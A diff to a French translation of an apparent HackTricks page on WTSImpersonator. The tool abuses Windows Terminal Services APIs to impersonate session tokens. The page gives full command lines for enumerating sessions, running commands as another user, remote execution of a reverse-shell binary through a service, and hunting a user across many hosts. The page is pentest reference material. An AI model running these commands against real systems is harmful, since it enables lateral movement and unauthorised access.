@@ -1,51 +1,53 @@
-# WTS Impersonator
+# <span class="translation-source-anchor" id="wts-impersonator"></span>Imposteur WTS
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**WTSImpersonator**, par Omri Baso, utilise les APIs Windows Terminal Services exposées via le named pipe RPC `\\pipe\LSM_API_service` pour énumérer les sessions ouvertes et démarrer un processus avec le token de l'utilisateur sélectionné. Il prend en charge l'énumération et l'exécution locales, ainsi que les workflows distants basés sur un service.<sup>[[1]](#references)</sup>
+**WTSImpersonator**, par Omri Baso, utilise les API Windows Terminal Services exposées via le canal nommé RPC `\\pipe\LSM_API_service` pour énumérer les sessions ouvertes et démarrer un processus avec le jeton d’un utilisateur sélectionné. Il prend en charge l’énumération et l’exécution locales, ainsi que les flux de travail distants basés sur un service.<sup>[[1]](#references)</sup>
 
-## Fonctionnalités principales
+## <span class="translation-source-anchor" id="core-functionality"></span>Fonctionnalités principales
 
-Son flux d'exécution local utilise la séquence d'API suivante :<sup>[[1]](#references)[[2]](#references)</sup>
+Son flux d’exécution local utilise la séquence d’API suivante :<sup>[[1]](#references)[[2]](#references)</sup>
+
 ```text
 WTSEnumerateSessionsA → WTSQuerySessionInformationA → WTSQueryUserToken → CreateProcessAsUserW
 ```
-## Modules et utilisation
 
-- **Énumérer les utilisateurs :** L'outil peut énumérer les sessions sur un hôte local ou distant.
+## <span class="translation-source-anchor" id="modules-and-usage"></span>Modules et utilisation
 
-- Localement :
-```bash
-.\WTSImpersonator.exe -m enum
-```
-- À distance, spécifiez une adresse IP ou un hostname :
-```bash
-.\WTSImpersonator.exe -m enum -s 192.168.40.131
-```
+- **Énumérer les utilisateurs :** L’outil peut énumérer les sessions sur l’hôte local ou un hôte distant.
 
-- **Exécuter des commandes :** Les modules `exec` et `exec-remote` nécessitent un contexte de service. Microsoft indique que `WTSQueryUserToken` exige que l'appelant s'exécute en tant que `LocalSystem` avec le privilège `SE_TCB_NAME`.<sup>[[2]](#references)</sup>
+  - Locally:
+    ```bash
+    .\WTSImpersonator.exe -m enum
+    ```
+  - À distance, indiquez une adresse IP ou un nom d’hôte :
+    ```bash
+    .\WTSImpersonator.exe -m enum -s 192.168.40.131
+    ```
 
-- Exécution de commandes locale :
-```bash
-.\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
-```
-- PsExec peut démarrer une invite de commandes `LocalSystem` à des fins de test :
-```bash
-.\PsExec64.exe -accepteula -s cmd.exe
-```
+- **Exécuter des commandes :** Les modules `exec` et `exec-remote` nécessitent un contexte de service. Microsoft indique que `WTSQueryUserToken` exige que l’appelant s’exécute en tant que `LocalSystem` avec le privilège `SE_TCB_NAME`.<sup>[[2]](#references)</sup>
 
-- **Exécution de commandes à distance :** Le mode distant crée un service sur la cible selon un workflow similaire à celui de PsExec et nécessite donc les droits permettant d'installer et de démarrer ce service.<sup>[[1]](#references)</sup>
+  - Exécution locale de commandes :
+    ```bash
+    .\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
+    ```
+  - PsExec peut lancer une invite de commandes `LocalSystem` pour les tests :
+    ```bash
+    .\PsExec64.exe -accepteula -s cmd.exe
+    ```
 
-- Exemple :
-```bash
-.\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
-```
+- **Exécution de commandes à distance :** Le mode distant crée un service sur la cible selon un flux de travail similaire à celui de PsExec et nécessite donc les droits permettant d’installer et de démarrer ce service.<sup>[[1]](#references)</sup>
 
-- **Recherche d'utilisateurs :** Le module `user-hunter` recherche la session d'un utilisateur donné dans une liste d'hôtes et tente d'exécuter le programme fourni dans ce contexte.<sup>[[1]](#references)</sup>
-- Exemple d'utilisation :
-```bash
-.\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
-```
+  - Example:
+    ```bash
+    .\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
+    ```
+
+- **Recherche d’utilisateurs :** Le module `user-hunter` parcourt une liste d’hôtes à la recherche de la session d’un utilisateur donné et tente d’exécuter le programme fourni dans ce contexte.<sup>[[1]](#references)</sup>
+  - Exemple d’utilisation :
+    ```bash
+    .\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
+    ```
 
 ## <span class="translation-source-anchor" id="references"></span>Références
 
